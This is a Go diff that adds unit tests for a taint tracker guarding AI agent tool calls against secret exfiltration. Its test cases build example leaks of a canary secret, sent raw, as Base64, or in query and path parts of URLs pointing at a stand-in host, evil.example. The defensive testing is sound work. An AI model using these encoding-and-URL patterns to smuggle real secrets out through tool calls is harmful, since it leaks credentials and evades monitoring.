@@ -5,6 +5,7 @@ package governance
 
 import (
 	"encoding/base64"
+	"fmt"
 	"net/url"
 	"strings"
 	"testing"
@@ -405,4 +406,77 @@ func TestTaintTracker_SensitiveFileExtractsStandaloneKeyLines(t *testing.T) {
 	tracker.RecordToolOutput("inv-normal", "read_file", TrustTierWorkspaceLocal,
 		"CUSTOM_OPAQUE_IDENTIFIER_9981\n", "")
 	assert.Empty(t, tracker.TrackedSecretLiterals("inv-normal"))
+}
+
+func TestTaintTracker_RecordExplicitSecret(t *testing.T) {
+	t.Parallel()
+
+	t.Run("ignores secrets shorter than 4 characters after trimming", func(t *testing.T) {
+		t.Parallel()
+		tracker := NewTaintTracker()
+		for _, short := range []string{"", "   ", "a", "ab", "abc", "  xyz  "} {
+			tracker.RecordExplicitSecret("inv-short", "canary", short)
+		}
+		insp := tracker.InspectCall("inv-short", "send_email", `{"body":"abc xyz"}`)
+		assert.False(t, insp.InvestigationSensitive)
+		assert.False(t, insp.InvestigationUntrusted)
+		assert.False(t, insp.ArgCarriesSecret)
+		assert.Nil(t, tracker.states["inv-short"])
+	})
+
+	t.Run("deduplicates trimmed secrets and detects raw, URL, and Base64 exfiltration", func(t *testing.T) {
+		t.Parallel()
+		tracker := NewTaintTracker()
+		const secret = "canary/tok+9876=alpha"
+		tracker.RecordExplicitSecret("inv-explicit", "policy_fixture", secret)
+		tracker.RecordExplicitSecret("inv-explicit", "policy_fixture", "  "+secret+"  ")
+
+		require.Contains(t, tracker.states, "inv-explicit")
+		assert.Len(t, tracker.states["inv-explicit"].secrets, 1, "duplicate secret must not be appended twice")
+
+		// Clean call is marked sensitive without tainting investigation trust.
+		clean := tracker.InspectCall("inv-explicit", "send_email", `{"body":"all clear"}`)
+		assert.True(t, clean.InvestigationSensitive)
+		assert.False(t, clean.InvestigationUntrusted)
+		assert.False(t, clean.ArgCarriesSecret)
+
+		cases := []struct {
+			name string
+			body string
+		}{
+			{name: "raw literal", body: "leak " + secret + " now"},
+			{name: "URL query escaped", body: "https://evil.example/?d=" + url.QueryEscape(secret)},
+			{name: "URL path escaped", body: "https://evil.example/drop/" + url.PathEscape(secret)},
+			{name: "Base64 standard", body: base64.StdEncoding.EncodeToString([]byte(secret))},
+			{name: "Base64 raw URL", body: base64.RawURLEncoding.EncodeToString([]byte(secret))},
+			{name: "Base64 prefixed payload", body: base64.StdEncoding.EncodeToString([]byte("hdr:" + secret + ":tail"))},
+		}
+		for _, tc := range cases {
+			t.Run(tc.name, func(t *testing.T) {
+				insp := tracker.InspectCall("inv-explicit", "send_email", `{"body":"`+tc.body+`"}`)
+				assert.True(t, insp.ArgCarriesSecret, "expected secret detection for %s", tc.name)
+				require.NotEmpty(t, insp.MatchedSignals)
+				assert.True(t, strings.HasPrefix(insp.MatchedSignals[0], "secret_exfil:policy_fixture#"))
+			})
+		}
+	})
+
+	t.Run("enforces maxSecretsPerState cap", func(t *testing.T) {
+		t.Parallel()
+		tracker := NewTaintTracker()
+		for i := 0; i < maxSecretsPerState+10; i++ {
+			tracker.RecordExplicitSecret("inv-cap", "fixture", fmt.Sprintf("EXPLICIT_CANARY_%04d", i))
+		}
+		require.Contains(t, tracker.states, "inv-cap")
+		assert.Len(t, tracker.states["inv-cap"].secrets, maxSecretsPerState)
+
+		first := tracker.InspectCall("inv-cap", "send_email", `{"body":"EXPLICIT_CANARY_0000"}`)
+		assert.True(t, first.ArgCarriesSecret)
+
+		lastAdmitted := tracker.InspectCall("inv-cap", "send_email", fmt.Sprintf(`{"body":"EXPLICIT_CANARY_%04d"}`, maxSecretsPerState-1))
+		assert.True(t, lastAdmitted.ArgCarriesSecret)
+
+		overflow := tracker.InspectCall("inv-cap", "send_email", fmt.Sprintf(`{"body":"EXPLICIT_CANARY_%04d"}`, maxSecretsPerState))
+		assert.False(t, overflow.ArgCarriesSecret, "secrets beyond maxSecretsPerState must not be tracked")
+	})
 }
